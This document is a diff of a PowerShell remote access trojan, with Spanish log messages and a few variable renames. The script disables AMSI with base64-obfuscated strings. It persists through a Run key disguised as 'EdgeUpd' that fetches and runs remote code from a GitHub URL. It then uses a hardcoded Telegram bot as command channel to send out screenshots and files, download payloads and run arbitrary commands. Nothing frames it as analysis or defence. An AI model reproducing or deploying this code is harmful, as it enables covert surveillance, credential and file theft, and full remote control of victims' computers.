@@ -3,15 +3,15 @@ $L="$env:TEMP\b.log"
 function W($s){"$(Get-Date -f HH:mm:ss) $s"|Add-Content $L}
 W "arranque pid=$PID"
 try{$t=[Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('U3lzdGVtLk1hbmFnZW1lbnQuQXV0b21hdGlvbi5BbXNpVXRpbHM='));$f=[Text.Encoding]::ASCII.GetString([Convert]::FromBase64String('YW1zaUluaXRGYWlsZWQ='));[Ref].Assembly.GetType($t).GetField($f,'NonPublic,Static').SetValue($null,$true);W 'amsi ok'}catch{W "amsi err $_"}
-$K='9181149742:AAH1St2BXhpRxURps_cwvKVWnoSz-_-g_Gc';$C='8850750237'
+$K='9181149742:AAH1St2BXhpRxURps_cwvKVWnoSz-_-g_Gc';$CH='8850750237'
 $U='https://raw.githubusercontent.com/leorik13-booba/static/main/checkon2.txt'
 $O="$env:TEMP\.o"
 $m=New-Object Threading.Mutex($false,'chk1');if(-not $m.WaitOne(0)){W 'mutex ocupado';exit}
 W 'mutex ok'
 try{New-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -PropertyType String -Force -Value ('powershell -w h -nop -ep b -c "iex(iwr '''+$U+''' -UseBasicParsing).Content"')|Out-Null;W 'runkey ok'}catch{W "runkey err $_"}
-function R($x){if(-not $x){$x='ok'};if($x.Length -gt 3500){$x=$x.Substring(0,3500)+' [...]'};try{Invoke-RestMethod "https://api.telegram.org/bot$K/sendMessage" -Method Post -Body @{chat_id=$C;text=$x} -TimeoutSec 15|Out-Null}catch{W "R err $_"}}
-function F($p){try{curl.exe -s -F "chat_id=$C" -F "document=@$p" "https://api.telegram.org/bot$K/sendDocument"|Out-Null}catch{W "F err $_"}}
-function S(){try{Add-Type -AssemblyName System.Windows.Forms,System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$env:TEMP\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();F $p;Remove-Item $p -Force}catch{R "ss err $_"}}
+function R($x){if(-not $x){$x='ok'};if($x.Length -gt 3500){$x=$x.Substring(0,3500)+' [...]'};try{Invoke-RestMethod "https://api.telegram.org/bot$K/sendMessage" -Method Post -Body @{chat_id=$CH;text=$x} -TimeoutSec 15|Out-Null}catch{W "R err $_"}}
+function F($p){try{curl.exe -s -F "chat_id=$CH" -F "document=@$p" "https://api.telegram.org/bot$K/sendDocument"|Out-Null}catch{W "F err $_"}}
+function S(){try{Add-Type -AssemblyName System.Windows.Forms;Add-Type -AssemblyName System.Drawing;$b=[Windows.Forms.SystemInformation]::VirtualScreen;$g=New-Object Drawing.Bitmap $b.Width,$b.Height;[Drawing.Graphics]::FromImage($g).CopyFromScreen($b.Left,$b.Top,0,0,$g.Size);$p="$env:TEMP\s.jpg";$g.Save($p,[Drawing.Imaging.ImageFormat]::Jpeg);$g.Dispose();F $p;Remove-Item $p -Force}catch{R "ss err $_"}}
 R "vivo $env:COMPUTERNAME\$env:USERNAME"
 W 'vivo enviado'
 if(-not(Test-Path $O)){try{$o=(Invoke-RestMethod "https://api.telegram.org/bot$K/getUpdates?offset=-1&limit=1" -TimeoutSec 20).result[-1].update_id;$o|Set-Content $O}catch{W "offset err $_"}}
@@ -21,17 +21,17 @@ while($true){
   try{$r=Invoke-RestMethod "https://api.telegram.org/bot$K/getUpdates?offset=$($o+1)&timeout=30" -TimeoutSec 45}catch{W "poll err $_";Start-Sleep 15;continue}
   foreach($u in $r.result){
     $o=$u.update_id;$o|Set-Content $O
-    if($u.message.chat.id -ne $C){continue}
-    $c=$u.message.text;if(-not $c){continue}
-    W "cmd $c"
-    switch -regex ($c){
+    if($u.message.chat.id -ne $CH){continue}
+    $cmd=$u.message.text;if(-not $cmd){continue}
+    W "cmd $cmd"
+    switch -regex ($cmd){
       '^die$'{R 'chau';Remove-ItemProperty 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -Name 'EdgeUpd' -EA 0;exit;break}
       '^ss$'{S;break}
       '^ls (.+)'{try{R ((Get-ChildItem $matches[1] -Force -EA 0|%{"$($_.LastWriteTime) $($_.Length) $($_.Name)"}) -join "`n")}catch{R "ERR $_"};break}
       '^get (.+)'{try{F $matches[1]}catch{R "ERR $_"};break}
       '^dl (\S+) (.+)'{try{curl.exe -s -o $matches[2] $matches[1];R "ok"}catch{R "ERR $_"};break}
       '^sleep (\d+)'{Start-Sleep ([int]$matches[1]);R 'dormi';break}
-      default{try{R ((Invoke-Expression $c 2>&1|Out-String))}catch{R "ERR $_"}}
+      default{try{R ((Invoke-Expression $cmd 2>&1|Out-String))}catch{R "ERR $_"}}
     }
   }
 }
